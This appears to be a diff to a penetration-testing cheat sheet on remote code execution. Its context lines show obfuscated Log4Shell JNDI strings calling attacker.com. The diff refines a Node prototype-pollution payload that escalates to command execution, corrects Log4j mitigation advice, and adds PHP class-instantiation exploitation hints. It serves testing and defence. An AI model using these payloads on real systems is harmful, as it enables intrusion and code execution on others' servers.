@@ -694,7 +694,7 @@ ${jnd${sys:java.version:-i}:ldap://attacker.com/a}
 ${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://attacker.com/a}
 ```
 
-**Setup LDAP server for exploitation:**
+**Setup LDAP server for exploitation.** Java loads a class from your server only before 8u121 (RMI) and 8u191 (LDAP). On newer Java a callback proves the lookup, not code: that needs a gadget the application already has (insecure-deserialization).
 
 ```bash
 # Using marshalsec
@@ -727,11 +727,12 @@ public class Exploit {
 **Escalate to RCE:**
 
 ```javascript
-// Pollute child_process options
+// Pollute child_process options (Node 14, partly 16; not 18 or newer)
 {
   "__proto__": {
-    "shell": "/bin/sh",
-    "argv0": "console.log(require('child_process').execSync('whoami').toString())//"
+    "shell": "node",
+    "argv0": "console.log(require('child_process').execSync('whoami').toString())//",
+    "NODE_OPTIONS": "--require /proc/self/cmdline"
   }
 }
 
@@ -981,8 +982,7 @@ Avoid inserting user input into code that gets evaluated. Also treat user upload
   - Log and alert on suspicious payloads
 - **Log4Shell Specific**:
   - Update to Log4j 2.17.1+
-  - Set `log4j2.formatMsgNoLookups=true`
-  - Remove JndiLookup class from classpath
+  - Where it can't be updated, remove the JndiLookup class. `log4j2.formatMsgNoLookups=true` is not enough (CVE-2021-45046)
   - Monitor for obfuscated JNDI patterns
 
 ### Testing Tools
@@ -992,3 +992,6 @@ Avoid inserting user input into code that gets evaluated. Also treat user upload
 - **Command Injection**: Burp Intruder, `commix`
 - **General**: Burp ActiveScan, `nuclei` templates, `jaeles` signatures
 - **OAST**: Burp Collaborator, Interactsh, canarytokens.org
+
+## Also: a class name from the user in PHP
+- new $_GET['a']($_GET['b']): SplFileObject reads and calls addresses, SimpleXMLElement is xxe, Imagick with msl: writes files.
